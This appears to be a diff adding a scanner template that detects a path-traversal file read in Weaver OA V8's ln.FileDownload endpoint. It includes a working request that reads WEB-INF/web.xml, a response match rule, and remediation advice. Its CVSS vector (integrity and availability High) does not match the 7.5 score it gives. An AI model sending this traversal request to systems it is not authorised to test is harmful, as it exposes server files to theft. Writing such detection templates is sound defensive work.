@@ -1,0 +1,57 @@
+Checked: false
+Id: 0
+VulnIde: vuln-conv2-awp-fanwei-lnfiledownload-fileread
+CVEId: ""
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: GET
+    Url: "/weaver/ln.FileDownload?fpath=../ecology/WEB-INF/web.xml"
+    Headers: ''
+    PostData: ''
+    AdditionalParams: ''
+    Remark: "fpath 参数未过滤，相对路径穿越读取 WEB-INF/web.xml"
+    ExecuteCondition: ""
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains
+    Content: |-
+      <web-app
+    Logic: ''
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 85
+Author: TestSecScan
+CweId: CWE-22
+CvssScore: '7.5'
+Fingerprint: 泛微OA
+Lang:
+  - java
+Tags:
+  - file-read
+TagStatus: auto
+TagSource: auto
+CvssVector: "CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:H/A:H"
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: 泛微OA V8 ln.FileDownload 任意文件读取漏洞
+    Description: |
+      泛微 OA V8 /weaver/ln.FileDownload 的 fpath 参数未做路径校验，可穿越读取应用任意文件。
+      判定依据：读取 WEB-INF/web.xml 时响应包含 <web-app 部署描述符。
+      已知边界：web.xml 为空时不命中。
+    Solution: |
+      对 fpath 参数做白名单校验；升级官方补丁。
+  en:
+    Name: Weaver OA V8 ln.FileDownload Arbitrary File Read
+    Description: |
+      The fpath parameter of ln.FileDownload lacks validation, allowing traversal reads. Detection: reading WEB-INF/web.xml returns the <web-app descriptor.
+      Known limits: empty web.xml does not hit.
+    Solution: |
+      Whitelist the fpath parameter; apply patches.
